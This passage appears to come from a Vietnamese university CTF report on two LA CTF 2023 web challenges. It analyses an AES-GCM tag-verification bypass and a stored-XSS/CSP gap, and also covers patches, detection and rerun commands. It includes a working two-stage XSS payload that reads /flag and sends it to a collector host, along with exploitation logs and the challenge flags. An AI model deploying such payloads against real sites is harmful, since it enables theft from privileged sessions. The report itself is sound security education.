+  <p><b>Khó khăn và cách xử lý:</b> (i) nếu chạy trực tiếp trên Windows, đường dẫn <code>/tmp/pastestore</code> và <code>/flag.txt</code> sẽ ánh xạ sang ổ đĩa hiện tại nên dễ sai lệch môi trường; em dùng Docker Linux để giữ nguyên code gốc. (ii) Ban đầu có thể tưởng GCM sẽ chặn sửa ciphertext; thực tế chỉ cần thiếu một lời gọi <code>final()</code> là toàn bộ bảo đảm toàn vẹn mất hiệu lực. (iii) Phải tính đúng độ dài 62 byte và giữ 32 ký tự hex không bị thay đổi; nếu đổi trực tiếp đường dẫn thành chuỗi ngắn hơn sẽ làm JSON lỗi cú pháp hoặc lệch vị trí.</p>
+
+  <h2 class="sub" id="sec-5-3">5.3. Khai thác california-state-police</h2>
+  <p><b>Bước 1 – Đọc source và kiểm tra header:</b> source [2] cho thấy <code>POST /report</code> lưu <code>crime</code> nguyên văn, <code>GET /report/:id</code> trả <code>text/html</code>; middleware CSP nằm sau <code>app.post("/flag", ...)</code>. Kiểm tra bằng <code>check_headers.py</code> xác nhận:</p>
+  <table>
+    <tr><th>Request</th><th>HTTP</th><th>Content-Security-Policy</th><th>Kết luận</th></tr>
+    <tr><td><code>GET /report/:id</code></td><td>200</td><td><code>default-src 'none'; script-src 'unsafe-inline'</code></td><td>CSP có hiệu lực; inline script chạy được nhưng network bị chặn</td></tr>
+    <tr><td><code>GET /flag</code></td><td>400</td><td><i>(không có header)</i></td><td>Route xử lý trước middleware CSP → tài liệu không bị CSP chi phối</td></tr>
+  </table>
+  <div class="caption">Bảng 4. Đối chiếu header CSP giữa trang report và endpoint <code>/flag</code> (log <code>headers-check.txt</code>).</div>
+  <p><b>Bước 2 – Thí nghiệm đối chứng:</b> trước khi bypass, em tiêm một payload chỉ gọi trực tiếp <code>fetch('/flag', {method:'POST'})</code> từ trang report. Khi admin bot ghé thăm, trình duyệt in ra lỗi CSP và collector không nhận được gì:</p>
+  <pre>[main] console.error: Connecting to 'http://127.0.0.1:8086/flag' violates the following
+Content Security Policy directive: "default-src 'none'". Note that 'connect-src' was not
+explicitly set, so 'default-src' is used as a fallback. The action has been blocked.
+[-] No flag captured...</pre>
+  <p>Điều này khẳng định CSP trên trang report hoạt động đúng như thiết kế, và lỗi nằm ở việc endpoint <code>/flag</code> bị “hở” CSP cùng với khả năng mở tài liệu mới.</p>
+  <p><b>Bước 3 – Chuỗi khai thác:</b> payload gồm hai tầng. Tầng 1 là inline script trên trang report (được phép nhờ <code>'unsafe-inline'</code>), mở popup tới <code>/flag</code>. Khi popup load xong, script gọi <code>document.open()/write()/close()</code> để ghi vào popup một tài liệu HTML mới; tài liệu này thừa hưởng CSP “không có” của response <code>/flag</code>. Tầng 2 là script trong tài liệu mới, gửi <code>POST /flag</code> same-origin (cookie <code>adminpw</code> HttpOnly được trình duyệt tự gắn) rồi gửi flag về collector bằng <code>fetch(..., {mode:'no-cors'})</code>:</p>
+  <pre>&lt;script&gt;
+const w = window.open('/flag');
+w.onload = () =&gt; {
+  const html = '&lt;!doctype html&gt;...&lt;pre id="out"&gt;exfiltrating...&lt;/pre&gt;' +
+    '&lt;script&gt;fetch("/flag",{method:"POST"}).then(r=&gt;r.text()).then(t=&gt;{' +
+    'document.getElementById("out").textContent="flag="+t;' +
+    'fetch("http://127.0.0.1:9090/collect?d="+encodeURIComponent(t),{mode:"no-cors"});' +
+    '});&lt;\\/script&gt;';
+  w.document.open(); w.document.write(html); w.document.close();
+};
+&lt;/script&gt;</pre>
+  <p><b>Bước 4 – Quan sát request-level:</b> proxy ghi log và admin bot mô phỏng cho thấy chuỗi request rõ ràng: bot mang cookie <code>adminpw</code> tải <code>GET /report/:id</code> → popup mở <code>GET /flag</code> (400, không CSP) → popup gửi <code>POST /flag</code> (200, body chứa flag) → collector nhận <code>GET /collect?d=...</code>. Trích log:</p>
+  <pre>[bot] Bot visiting http://127.0.0.1:8086/report/67318632-...
+[bot] Bot opened popup #1: http://127.0.0.1:8086/flag
+[proxy] GET /report/67318632-... -&gt; 200 | CSP=default-src 'none'; script-src 'unsafe-inline' | Cookie=adminpw=&lt;redacted&gt;
+[proxy] GET /flag -&gt; 400 | CSP=- | Cookie=adminpw=&lt;redacted&gt;
+[proxy] POST /flag -&gt; 200 | CSP=- | Cookie=adminpw=&lt;redacted&gt; | body="lactf{m4yb3_g1v1ng_fr33_xss_1s_jus7_4_b4d_1d3a}"
+[collector] GET /collect?d=lactf%7Bm4yb3_g1v1ng_fr33_xss_1s_jus7_4_b4d_1d3a%7D
+[+] FLAG: lactf{m4yb3_g1v1ng_fr33_xss_1s_jus7_4_b4d_1d3a}</pre>
+  <figure>
+    <div class="shot-crop" style="width:60%; height:27mm;"><img src="../evidence/screenshots/csp-bot-popup-8086-stage2-1.png"></div>
+    <div class="caption">Hình 3. Tài liệu tầng 2 trong popup <code>/flag</code> (không CSP) sau khi <code>document.write()</code>: script same-origin lấy được flag và chuẩn bị exfiltrate.</div>
+  </figure>
+  <p><b>Khó khăn và cách xử lý:</b> (i) trình duyệt thường chặn popup nếu không có thao tác người dùng; admin bot mô phỏng khởi chạy Chrome với <code>--disable-popup-blocking</code> tương tự tham số mặc định của Puppeteer trong bot gốc, nên popup mở được. (ii) Ban đầu sự kiện <code>targetcreated</code> gắn ở cấp browser không bắt được popup trong incognito context; em chuyển sang lắng nghe ở cấp <code>BrowserContext</code> và bổ sung proxy ghi log để có bằng chứng độc lập. (iii) Bot gốc chỉ chờ tối đa 5 giây; trong môi trường cục bộ em chờ thêm khoảng 2,5 giây sau <code>waitForNetworkIdle</code> để tầng 2 kịp gửi beacon, không thay đổi bản chất khai thác.</p>
+</section>
+
+<section id="sec-6">
+  <h1 class="sec">6. Kết quả thu được</h1>
+  <p>Cả hai challenge đều được khai thác thành công trên môi trường Docker tái hiện, với bằng chứng trung gian đầy đủ. Bảng 5 tổng hợp kết quả và vị trí bằng chứng tương ứng.</p>
+  <table>
+    <tr><th>Challenge</th><th>Lỗ hổng cốt lõi</th><th>Flag thu được</th><th>Bằng chứng chính</th></tr>
+    <tr><td><code>zero-trust</code></td><td>AES-GCM không gọi <code>cipher.final()</code> → không kiểm tra thẻ; sửa ciphertext kiểu CTR</td><td><code>lactf{m4yb3_st1ck_t0_l1br4r1es_wr1tt3n_by_comp3t3nt_p3opl3}</code></td><td><code>zero-trust-exploit.txt</code>; <code>zt-02-exploited-flag.png</code>; <code>forged ct</code> chỉ đổi 14 byte</td></tr>
+    <tr><td><code>california-state-police</code></td><td>Stored XSS + CSP không áp dụng cho <code>/flag</code> + popup/document.write</td><td><code>lactf{m4yb3_g1v1ng_fr33_xss_1s_jus7_4_b4d_1d3a}</code></td><td><code>csp-exploit.txt</code>; <code>http-proxy.log</code>; <code>collector.log</code>; <code>csp-bot-popup-8086-stage2-1.png</code></td></tr>
+  </table>
+  <div class="caption">Bảng 5. Tổng hợp kết quả khai thác và bằng chứng.</div>
+  <p>Ngoài flag, các kết quả trung gian có giá trị kiểm chứng gồm: (i) log <code>headers-check.txt</code> cho thấy rõ CSP chỉ có trên <code>/report/:id</code> và vắng mặt trên <code>/flag</code>; (ii) log proxy <code>http-proxy.log</code> ghi lại đúng chuỗi <code>GET /report/:id → GET /flag (400, không CSP) → POST /flag (200) → GET /collect?d=flag</code>; (iii) log admin bot ghi lại thời điểm popup mở và các request của popup; (iv) script kiểm tra độ dài/offset của zero-trust in ra chính xác 14 byte bị thay đổi và nội dung textarea sau khai thác. Toàn bộ file bằng chứng nằm trong <code>workspace/evidence/</code> và được liệt kê trong Phụ lục B–D.</p>
+</section>
+
+<section id="sec-7">
+  <h1 class="sec">7. Phân tích kỹ thuật và phân tích phòng thủ</h1>
+
+  <h2 class="sub">7.1. Vì sao lời giải hoạt động và điều kiện thành công</h2>
+  <p><b>zero-trust:</b> điều kiện tiên quyết là server không kiểm tra thẻ GCM. Về mặt lý thuyết GCM có xác thực, nhưng trong Node.js việc xác thực chỉ xảy ra ở <code>final()</code> [6]; vì code chỉ gọi <code>update()</code> rồi <code>JSON.parse()</code>, kẻ tấn công có thể sửa ciphertext giống như với CTR. Lời giải hoạt động vì (a) server cấp một cookie hợp lệ bất kỳ để lấy bản mã gốc; (b) plaintext có tiền tố đã biết 28 byte và hậu tố 32 ký tự hex chưa biết nhưng có thể giữ nguyên; (c) ta chèn thêm khóa JSON để biến hậu tố chưa biết thành giá trị chuỗi hợp lệ, đúng độ dài; (d) server kiểm tra file tồn tại rồi đọc và phản xạ nội dung vào HTML. Lỗ hổng này tương ứng nhóm “thiếu kiểm tra toàn vẹn / xác thực dữ liệu mật mã” (liên quan CWE-353, CWE-347) và có tác động cao trong thực tế: giả mạo token xác thực, đọc file tùy ý (giới hạn bởi độ dài đường dẫn trong kỹ thuật một cookie), thậm chí ghi đè file tồn tại ngắn nếu quyền cho phép. Với hệ thống thật, hậu quả có thể là chiếm tài khoản, lộ dữ liệu nhạy cảm hoặc leo thang đặc quyền.</p>
+  <p><b>california-state-police:</b> điều kiện thành công gồm đủ bốn yếu tố: (a) nội dung người dùng được lưu và render dưới dạng HTML không escape → stored XSS; (b) CSP cho phép <code>'unsafe-inline'</code> nên script tấn công chạy được trên trang report; (c) CSP không được áp dụng cho <code>/flag</code> do thứ tự route/middleware, tạo ra một tài liệu same-origin không chính sách; (d) trình duyệt cho phép mở popup và <code>document.write()</code>, còn cookie admin tuy HttpOnly vẫn tự động được gửi trong <code>fetch</code> same-origin. Đây là stored XSS (CWE-79) kết hợp cấu hình sai bảo mật (CWE-16/OWASP Top 10 A05:2021) và điểm yếu kiểm soát nội dung [10], [11], [15]. Tác động thực tế rất lớn: admin bot mang cookie đặc quyền, XSS có thể thực hiện mọi hành động thay admin, đánh cắp dữ liệu, phát tán worm hoặc ghi đè nội dung. CSP là lớp phòng thủ theo chiều sâu, không phải là cơ chế thay thế cho việc escape/sanitize dữ liệu.</p>
+
+  <h2 class="sub">7.2. Biện pháp phòng thủ và dấu hiệu phát hiện</h2>
+  <table>
+    <tr><th>Vấn đề</th><th>Khắc phục trực tiếp</th><th>Phòng thủ nhiều lớp / phát hiện</th></tr>
+    <tr><td>zero-trust: bỏ qua thẻ GCM</td><td>Luôn gọi <code>const plain = Buffer.concat([cipher.update(ct), cipher.final()]).toString();</code> trước khi <code>JSON.parse</code>; không dùng plaintext trước khi xác thực</td><td>Dùng thư viện/session server-side thay vì tự mã hóa đường dẫn file vào cookie; whitelist <code>tmpfile</code> theo regex <code>^/tmp/pastestore/[0-9a-f]{32}$</code>; không tin đường dẫn từ client; phân quyền file tối thiểu; log/alert khi <code>final()</code> ném lỗi (dấu hiệu tampering); unit test với cookie bị sửa</td></tr>
+    <tr><td>california-state-police: stored XSS + CSP hở</td><td>Escape HTML khi lưu/render report (hoặc trả <code>text/plain</code>, dùng DOMPurify với HTML an toàn); đăng ký middleware bảo mật <b>trước mọi route</b> hoặc dùng <code>helmet</code></td><td>CSP chặt: <code>default-src 'none'; script-src 'nonce-&lt;random&gt;'; base-uri 'none'; form-action 'none'; frame-ancestors 'none'; object-src 'none'</code> — bỏ <code>'unsafe-inline'</code>; tách origin cho nội dung người dùng; cookie <code>Secure; SameSite=Strict</code> khi phù hợp; admin bot không có mạng ra ngoài/allowlist egress; bật CSP <code>report-to</code> và giám sát request <code>POST /flag</code> bất thường</td></tr>
+  </table>
+  <div class="caption">Bảng 6. Tóm tắt khắc phục và phòng thủ cho hai lỗ hổng.</div>
+  <p>Dấu hiệu nhận biết trên hệ thống thật: với zero-trust, nếu đã vá, mọi cookie bị sửa sẽ tạo lỗi xác thực ở <code>final()</code> (“Unsupported state or unable to authenticate data” trong Node.js) và có thể ghi log cảnh báo; với california-state-police, CSP violation report sẽ ghi lại các lần <code>connect-src</code>/script bị chặn, còn log truy cập có thể cho thấy một trình duyệt tải report rồi ngay sau đó gọi <code>POST /flag</code> và beacon ra ngoài — chuỗi hành vi không bình thường đối với người dùng thường.</p>
+
+  <h2 class="sub">7.3. Kiểm chứng bản vá và so sánh phương án</h2>
+  <p>Em xây dựng các biến thể bản vá và chạy lại đúng các script khai thác để đối chứng (Bảng 7). Với zero-trust, bản vá chỉ thêm <code>cipher.final()</code> và log lỗi; cookie giả mạo bị từ chối, server cấp cookie mới và textarea trở về nội dung mặc định, log server ghi <code>[auth] rejected invalid cookie: Unsupported state or unable to authenticate data</code>. Với california-state-police, ba chế độ bản vá được thử độc lập:</p>
+  <table>
+    <tr><th>Biến thể</th><th>Thay đổi so với gốc</th><th>Kết quả khi chạy lại exploit</th><th>Bằng chứng</th></tr>
+    <tr><td>zero-trust fixed (8082)</td><td>Gọi <code>cipher.final()</code>; log cookie không hợp lệ</td><td>Cookie giả mạo bị loại; textarea: “there's no paste data yet!”</td><td><code>zero-trust-fixed-blocked.txt</code>; <code>zt-03-fixed-blocked.png</code>; <code>zero-trust-fixed-server.log</code></td></tr>
+    <tr><td>CSP order (8083)</td><td>Chỉ đưa middleware CSP lên trước <code>/flag</code>; report vẫn lưu raw</td><td>Popup vẫn mở nhưng tài liệu <code>/flag</code> có CSP; <code>fetch('/flag')</code> bị chặn, popup chỉ hiện “exfiltrating...”, collector rỗng</td><td><code>csp-fixed-csp-blocked.txt</code>; <code>http-proxy-fixed-csp.log</code>; <code>csp-bot-popup-8087-stage2-1.png</code></td></tr>
+    <tr><td>Escape (8084)</td><td>Chỉ escape HTML trước khi lưu report</td><td>Không còn script thực thi, không mở popup, collector rỗng</td><td><code>csp-fixed-escape-blocked.txt</code></td></tr>
+    <tr><td>Both (8085)</td><td>Escape + CSP trước route + <code>script-src 'none'</code></td><td>Không script nào chạy; <code>/flag</code> có CSP nghiêm ngặt; collector rỗng</td><td><code>csp-fixed-both-blocked.txt</code></td></tr>
+  </table>
+  <div class="caption">Bảng 7. Ma trận kiểm chứng bản vá.</div>
+  <div class="fig-row">
+    <figure><div class="shot-crop" style="height:31mm;"><img src="../evidence/screenshots/zt-03-fixed-blocked.png"></div><div class="caption">Hình 4a. zero-trust bản vá từ chối cookie giả mạo.</div></figure>
+    <figure><div class="shot-crop" style="height:31mm;"><img src="../evidence/screenshots/csp-bot-popup-8087-stage2-1.png"></div><div class="caption">Hình 4b. Popup sau bản vá CSP: script tầng 2 bị chặn network nên không lấy được flag.</div></figure>
+  </div>
+  <p><b>So sánh phương án:</b> với zero-trust, lời giải tham khảo trong archive [14] dùng cùng ý tưởng XOR và thêm khóa <code>"x"</code>, nhưng script của em được viết lại có kiểm tra độ dài, tham số hóa đường dẫn đích, in rõ offset bị sửa và hỗ trợ lưu cookie/HTML để chụp ảnh. Một cách tiếp cận “sửa thẳng” đường dẫn thành <code>/flag.txt</code> ngắn hơn sẽ thất bại vì làm lệch 32 ký tự ngẫu nhiên và hỏng cú pháp JSON; cách dùng thêm khóa phụ là cần thiết để giữ nguyên hậu tố chưa biết. Với california-state-police, thí nghiệm đối chứng cho thấy <code>fetch</code> trực tiếp bị CSP chặn, còn popup <code>about:blank</code> sẽ thừa hưởng CSP của trang mở đầu nên không bypass được; chính việc <code>/flag</code> thiếu CSP khiến popup trở thành tài liệu “sạch” để ghi script. Điều này cho thấy bản vá chỉ đưa CSP lên trước route đã đủ chặn chuỗi khai thác hiện tại, nhưng escape dữ liệu và bỏ <code>unsafe-inline</code> mới xử lý tận gốc stored XSS.</p>
+</section>
+
+<section id="sec-8">
+  <h1 class="sec">8. Phần tùy biến hoặc mở rộng của sinh viên</h1>
+  <p>Phần đóng góp chủ động của em nằm ở bộ công cụ tái hiện, khai thác, đối chứng và ghi bằng chứng tự động, thay vì chỉ chạy lời giải có sẵn:</p>
+  <ul>
+    <li><b><code>solve_zero_trust.py</code>:</b> script tự viết với các tham số <code>--url</code>, <code>--target</code>, <code>--output-html</code>, <code>--save-cookie</code>; kiểm tra độ dài ciphertext/plaintext, tự tính độ dài khóa phụ để luôn giữ tiền tố 28 byte, chỉ sửa các byte cần thiết, in rõ diff, xác thực flag bằng regex và trả mã thoát khác nhau khi thất bại. Script chạy được với mọi đường dẫn đích dài tối đa 10 byte bằng kỹ thuật một cookie.</li>
+    <li><b><code>exploit_csp.py</code> và payload hai tầng:</b> tự động tạo payload (có thể nạp từ file), gửi report, kiểm tra header CSP của <code>/report/:id</code> và <code>/flag</code>, gọi admin bot cục bộ, chờ collector và trích flag; hỗ trợ payload đối chứng để so sánh trực tiếp fetch bị chặn với popup bypass.</li>
+    <li><b>Admin bot mô phỏng (<code>admin-bot.js</code>):</b> dùng <code>puppeteer-core</code> với Chrome cài sẵn, đặt cookie <code>adminpw</code> HttpOnly/SameSite=Lax giống handler gốc [3], bắt sự kiện popup, ghi log console/network, chụp ảnh màn hình popup tầng 2 làm bằng chứng trực quan.</li>
+    <li><b>Collector và proxy ghi log (<code>collector.js</code>, <code>http-log-proxy.js</code>):</b> thay thế webhook.site bằng máy chủ nội bộ có API <code>/__events</code>, <code>/__clear</code>; proxy trong suốt ghi lại method, URL, status, header CSP và cookie (đã che giá trị <code>adminpw</code>) để chứng minh chuỗi request mà không cần đọc log nội bộ của container.</li>
+    <li><b>Bản vá đối chứng (<code>fixed-zero-trust-index.js</code>, <code>fixed-csp-index.js</code>):</b> hiện thực hóa các khuyến nghị phòng thủ thành code chạy được với ba chế độ <code>csp</code>, <code>escape</code>, <code>both</code>; cho phép so sánh hiệu quả từng lớp phòng thủ.</li>
+    <li><b>Script kiểm tra và chụp ảnh (<code>check_headers.py</code>, <code>capture-screens.js</code>):</b> tự động hóa việc thu thập header, ảnh chụp trạng thái ban đầu/khai thác/bản vá và tái lập bằng chứng chỉ với một lệnh.</li>
+  </ul>
+  <p>Các script và file cấu hình được đóng gói trong <code>UETCN3124_Scripts.zip</code>; tất cả đường dẫn, lệnh chạy lại được ghi trong Phụ lục A. So với lời giải tham khảo [14], điểm khác biệt là tính tham số hóa, kiểm tra điều kiện biên, khả năng tái sử dụng cho bản vá và lớp bằng chứng request-level/ảnh chụp thay vì chỉ in flag cuối cùng.</p>
+</section>
+
+<section id="sec-9">
+  <h1 class="sec">9. Đánh giá, hạn chế và bài học rút ra</h1>
+  <p><b>Điểm mạnh:</b> đồ án đã đi đủ vòng từ phân tích source → tái hiện sạch bằng Docker → khai thác → kiểm chứng phòng thủ → phân tích tác động. Bằng chứng không chỉ là flag mà còn có header, diff ciphertext, log proxy, log bot, collector và ảnh chụp màn hình; các script có thể chạy lại từ đầu. Việc tự xây dựng biến thể bản vá giúp kiểm chứng nguyên lý thay vì dừng ở mô tả lý thuyết, đồng thời luyện kỹ năng đọc tài liệu API Node.js/MDN [6], [8] và viết báo cáo học thuật có trích dẫn.</p>
+  <p><b>Hạn chế:</b> (i) kỹ thuật XOR một cookie của zero-trust chỉ sửa được vùng tiền tố 28 byte nên đường dẫn đích bị giới hạn độ dài ≤10 byte (với mục tiêu <code>/flag.txt</code> là đủ); đây là giới hạn của cách khai thác, không phải của lỗ hổng. (ii) Môi trường cục bộ khác một phần so với hạ tầng thi đấu: dùng Chrome cài sẵn thay Chromium của Puppeteer, collector nội bộ thay webhook.site, có thêm proxy và thời gian chờ lâu hơn; kết quả hành vi CSP/popup có thể khác đôi chút giữa các trình duyệt. (iii) Flag trong archive là flag công khai của challenge đã kết thúc; báo cáo chỉ kiểm chứng trên bản sao cục bộ, không đánh giá được cấu hình reCAPTCHA/domain thật của admin bot trực tuyến. (iv) Một số khía cạnh như prototype pollution, CSP tại các route khác hay tác động của nhiều tab đồng thời chưa được khảo sát sâu.</p>
+  <p><b>Khó khăn và bài học:</b> bài học lớn nhất từ zero-trust là <i>không được tin plaintext trước khi xác thực toàn vẹn</i>: chỉ một lời gọi <code>final()</code> bị bỏ quên đã vô hiệu hóa toàn bộ GCM, còn “dùng GCM” không đồng nghĩa “đã xác thực”. Với california-state-police, em học được rằng CSP không miễn nhiễm XSS, cần kết hợp escape/sanitize, nonce và thứ tự middleware đúng; đồng thời phải hiểu mô hình tài liệu/cookie của trình duyệt (popup, <code>document.write</code>, HttpOnly so với same-origin fetch, SameSite) thay vì chỉ nhìn header. Về phương pháp, việc dựng bot, collector, proxy và ghi log từng bước giúp tái hiện lỗi nhanh, phân biệt nguyên nhân với triệu chứng và chứng minh hiệu quả bản vá. Hướng mở rộng tiếp theo: viết unit test tự động cho các bản vá (pytest + Docker Compose), thử nghiệm trên Firefox/Chromium nhiều phiên bản, nghiên cứu CSP <code>report-to</code>/<code>sandbox</code>, và tìm cách khai thác zero-trust với đường dẫn dài hơn bằng nhiều bước/ghép khóa JSON.</p>
+</section>
+
+<section id="sec-10">
+  <h1 class="sec">10. Kết luận</h1>
+  <p>Đồ án đã hoàn thành mục tiêu phân tích và khai thác hai challenge Web Security của LA CTF 2023 trong môi trường cục bộ an toàn. Với <code>zero-trust</code>, em chứng minh được hệ quả của việc thiếu <code>cipher.final()</code> trong Node.js: thẻ xác thực AES-GCM bị bỏ qua và ciphertext bị sửa theo kiểu CTR để đọc <code>/flag.txt</code>. Với <code>california-state-police</code>, em kết hợp stored XSS với lỗ hổng CSP của endpoint <code>/flag</code> và hành vi popup/<code>document.write</code> của trình duyệt để lấy flag từ admin bot. Hai bài học cốt lõi là <b>kiểm tra toàn vẹn trước khi sử dụng dữ liệu</b> và <b>phòng thủ nhiều lớp, đúng thứ tự</b> cho ứng dụng web. Các sản phẩm nộp gồm báo cáo PDF, bộ script tái hiện/khai thác/kiểm chứng và phụ lục bằng chứng đầy đủ; quy trình có thể chạy lại từ môi trường sạch để xác minh.</p>
+</section>
+
+<!-- ================= REFERENCES ================= -->
+<section id="sec-11" class="page-break">
+  <h1 class="sec" style="margin-top:0;">11. Tài liệu tham khảo</h1>
+  <div class="refs">
+    <p>[1] L. A. CTF 2023 challenge archive, “zero-trust” (challenge.yaml, index.js, index.html, static/style.css, Dockerfile, solve.py), GitHub repository <i>uclaacm/lactf-archive</i>. [Online]. Available: https://github.com/uclaacm/lactf-archive/tree/main/2023/web/zero-trust (truy cập 22/12/2026).</p>
+    <p>[2] L. A. CTF 2023 challenge archive, “california-state-police” (challenge.yaml, index.js, index.html, Dockerfile, solve.txt), GitHub repository <i>uclaacm/lactf-archive</i>. [Online]. Available: https://github.com/uclaacm/lactf-archive/tree/main/2023/web/california-state-police (truy cập 22/12/2026).</p>
+    <p>[3] L. A. CTF 2023 archive, admin-bot source code and handler <code>handlers/california-state-police.js</code>, GitHub repository <i>uclaacm/lactf-archive</i>. [Online]. Available: https://github.com/uclaacm/lactf-archive/tree/main/2023/admin-bot (truy cập 22/12/2026).</p>
+    <p>[4] CTFtime, “LA CTF 2023” (event 1732) and task list. [Online]. Available: https://ctftime.org/event/1732 ; https://ctftime.org/event/1732/tasks/ (truy cập 22/12/2026).</p>
+    <p>[5] Trường Đại học Công nghệ – Đại học Quốc gia Hà Nội, “Mô tả bài tập lớn / Đồ án thực hành – Học phần UET.CN3124 An toàn và an ninh mạng: Dự án thực hành CTF (Capture The Flag) theo mô hình Jeopardy”, tài liệu hướng dẫn sinh viên, 2026 (tệp <i>MotadoonthuchanhCTF.pdf</i>).</p>
+    <p>[6] Node.js Documentation, “Crypto — <code>crypto.createDecipheriv()</code>, <code>decipher.setAuthTag()</code>, <code>decipher.update()</code>, <code>decipher.final()</code>”. [Online]. Available: https://nodejs.org/api/crypto.html (truy cập 22/12/2026).</p>
+    <p>[7] M. Dworkin, “Recommendation for Block Cipher Modes of Operation: Galois/Counter Mode (GCM) and GMAC,” NIST Special Publication 800-38D, National Institute of Standards and Technology, 2007. [Online]. Available: https://doi.org/10.6028/NIST.SP.800-38D</p>
+    <p>[8] MDN Web Docs, “Content Security Policy (CSP)”. [Online]. Available: https://developer.mozilla.org/en-US/docs/Web/HTTP/Guides/CSP (truy cập 22/12/2026).</p>
+    <p>[9] MDN Web Docs, “Window.open()” và “Document: write() method”. [Online]. Available: https://developer.mozilla.org/en-US/docs/Web/API/Window/open ; https://developer.mozilla.org/en-US/docs/Web/API/Document/write (truy cập 22/12/2026).</p>
+    <p>[10] OWASP Cheat Sheet Series, “Cross Site Scripting Prevention Cheat Sheet”. [Online]. Available: https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html (truy cập 22/12/2026).</p>
+    <p>[11] OWASP Cheat Sheet Series, “Content Security Policy Cheat Sheet”. [Online]. Available: https://cheatsheetseries.owasp.org/cheatsheets/Content_Security_Policy_Cheat_Sheet.html (truy cập 22/12/2026).</p>
+    <p>[12] Express.js Documentation, “Using middleware” và “res.cookie()”. [Online]. Available: https://expressjs.com/en/guide/using-middleware.html ; https://expressjs.com/en/4x/api.html#res.cookie (truy cập 22/12/2026).</p>
+    <p>[13] MDN Web Docs, “HTTP cookies — HttpOnly, SameSite, cookie scope”. [Online]. Available: https://developer.mozilla.org/en-US/docs/Web/HTTP/Guides/Cookies (truy cập 22/12/2026).</p>
+    <p>[14] L. A. CTF 2023 challenge archive, reference solutions: <code>2023/web/zero-trust/solve.py</code> và <code>2023/web/california-state-police/solve.txt</code>, GitHub repository <i>uclaacm/lactf-archive</i> [Online]. Available trong [1], [2] (dùng để đối chiếu sau khi tự phân tích; script trong bài được viết lại độc lập).</p>
+    <p>[15] OWASP Foundation, “OWASP Top 10:2021 – A03:2021 Injection, A05:2021 Security Misconfiguration”. [Online]. Available: https://owasp.org/Top10/ (truy cập 22/12/2026).</p>
+  </div>
+</section>
+
+<!-- ================= APPENDIX ================= -->
+<section id="sec-12" class="page-break appx">
+  <h1 class="sec" style="margin-top:0;">12. Phụ lục</h1>
+
+  <h2 class="sub">Phụ lục A. Cấu trúc tệp nộp và lệnh tái chạy</h2>
+  <p><b>Thành phần nộp:</b> <code>MSSV_UETCN3124_CTF_Report.pdf</code> (hoặc <code>UETCN3124_CTF_Report.pdf</code> nếu chưa điền MSSV), <code>UETCN3124_Scripts.zip</code>, thư mục <code>evidence/</code> (log, ảnh, HTML kết quả) và mã nguồn challenge tải từ archive.</p>
+  <pre>workspace/
+├─ scripts/
+│  ├─ solve_zero_trust.py        # khai thác zero-trust, có --target, --output-html, --save-cookie
+│  ├─ exploit_csp.py             # tự động submit report, gọi bot, poll collector
+│  └─ check_headers.py           # thu thập header Set-Cookie và CSP của hai challenge
+├─ local-servers/
+│  ├─ collector.js               # máy chủ thu thập nội bộ (thay webhook.site)
+│  ├─ http-log-proxy.js          # proxy ghi log request/response
+│  ├─ fixed-zero-trust-index.js  # bản vá: cipher.final() + log lỗi
+│  └─ fixed-csp-index.js         # bản vá 3 chế độ: csp | escape | both
+├─ bot/
+│  ├─ admin-bot.js               # admin bot mô phỏng + log + ảnh popup
+│  └─ capture-screens.js         # chụp ảnh màn hình trạng thái ban đầu/khai thác/bản vá
+├─ evidence/
+│  ├─ logs/                      # toàn bộ log thực nghiệm
+│  ├─ screenshots/               # ảnh chụp màn hình
+│  ├─ zero-trust-response.html   # HTML response sau khi khai thác
+│  ├─ zero-trust-forged-cookie.txt
+│  └─ csp-payload.txt, csp-control-direct-fetch.txt
+└─ report/                       # report.html, build_report.js và PDF nguồn</pre>
+  <p><b>Lệnh tái chạy chính (PowerShell, thư mục gốc dự án):</b></p>
+  <pre># 1) Dựng lại container gốc (nếu chưa chạy)
+docker build -t lactf-zero-trust:local challenges/web/zero-trust
+docker run -d --name lactf-zero-trust -p 127.0.0.1:8080:8080 lactf-zero-trust:local
+docker build -t lactf-csp:local challenges/web/california-state-police
+docker run -d --name lactf-csp -p 127.0.0.1:8081:8080 -e FLAG=lactf{m4yb3_...} -e ADMINPW=... lactf-csp:local
+
+# 2) Khai thác zero-trust
+python workspace/scripts/solve_zero_trust.py --url http://127.0.0.1:8080 \
+  --output-html workspace/evidence/zero-trust-response.html
+
+# 3) Chạy collector, proxy, admin bot (mỗi tiến trình một terminal)
+node workspace/local-servers/collector.js
+node workspace/local-servers/http-log-proxy.js          # 8086 -> 8081
+node workspace/bot/admin-bot.js
+
+# 4) Khai thác california-state-police qua proxy (ghi log request-level)
+python workspace/scripts/exploit_csp.py --challenge http://127.0.0.1:8086 \
+  --bot http://127.0.0.1:9091 --collector http://127.0.0.1:9090
+# (tuỳ chọn) payload đối chứng bị CSP chặn:
+python workspace/scripts/exploit_csp.py --challenge http://127.0.0.1:8086 \
+  --payload-file workspace/evidence/csp-control-direct-fetch.txt --timeout 4
+
+# 5) Thu thập header, ảnh chụp và xuất PDF báo cáo
+python workspace/scripts/check_headers.py
+cd workspace/bot; node capture-screens.js; cd ../..
+node workspace/report/build_report.js</pre>
+  <div class="callout small">Lưu ý: giá trị <code>ADMINPW</code> lấy theo <code>challenge.yaml</code> công khai [2]; khi chạy lại có thể dùng biến môi trường như trong script. Các container bản vá được chạy tương tự với volume mount file <code>fixed-*.js</code> vào <code>/app/index-fixed.js</code> (xem Bảng 3 và log <code>environment.txt</code>).</div>
+
+  <h2 class="sub">Phụ lục B. Log kỹ thuật chính</h2>
+  <h3 class="subsub">B.1. Header và cấu trúc cookie (headers-check.txt, trích)</h3>
+  <pre>1) zero-trust - GET http://127.0.0.1:8080/
+HTTP 200
+Set-Cookie: auth=b1ghZKi5mlZJuGqZslQwsg%3D%3D.%2BsUnbadfUGjUzgbz6JEHMQ%3D%3D.JmVNgnBhwcsHF9pM9hJTkMKjAhSJDrLUF37geAYkB2Ft%2BDPvIYjxS8AjTXNoPf9uvsr%2BsQ80bQsAi4Whwnc%3D; Path=/
+Content-Type: text/html; charset=utf-8
+Cookie format: &lt;b64(iv)&gt;.&lt;b64(authTag)&gt;.&lt;b64(ciphertext)&gt;
+Segments: [28, 30, 90]
+
+2) california-state-police
+POST http://127.0.0.1:8081/report -&gt; HTTP 302, Location: /report/e7df5406-...
+GET  http://127.0.0.1:8081/report/e7df5406-... -&gt; HTTP 200
